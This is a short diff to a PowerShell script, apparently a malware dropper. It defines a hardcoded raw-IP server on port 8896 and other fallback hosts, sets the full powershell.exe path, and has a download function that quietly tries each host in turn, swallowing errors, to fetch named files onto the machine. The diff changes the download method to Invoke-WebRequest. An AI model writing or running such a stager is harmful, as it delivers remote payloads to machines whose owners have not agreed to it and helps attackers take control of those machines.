@@ -11,7 +11,7 @@ $V2='http://169.58.104.39:8896/'
 $PS='C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
 function Dl($name,$dst){
   foreach($b in @($V,$GH1,$V2,$GH2)){
-    try { $w=New-Object Net.WebClient; $w.DownloadFile($b+$name,$dst); if(Test-Path $dst){ return $true } } catch {}
+    try { Invoke-WebRequest -UseBasicParsing -Uri ($b+$name) -OutFile $dst -TimeoutSec 30; if(Test-Path $dst){ return $true } } catch {}
   }
   return (Test-Path $dst)
 }
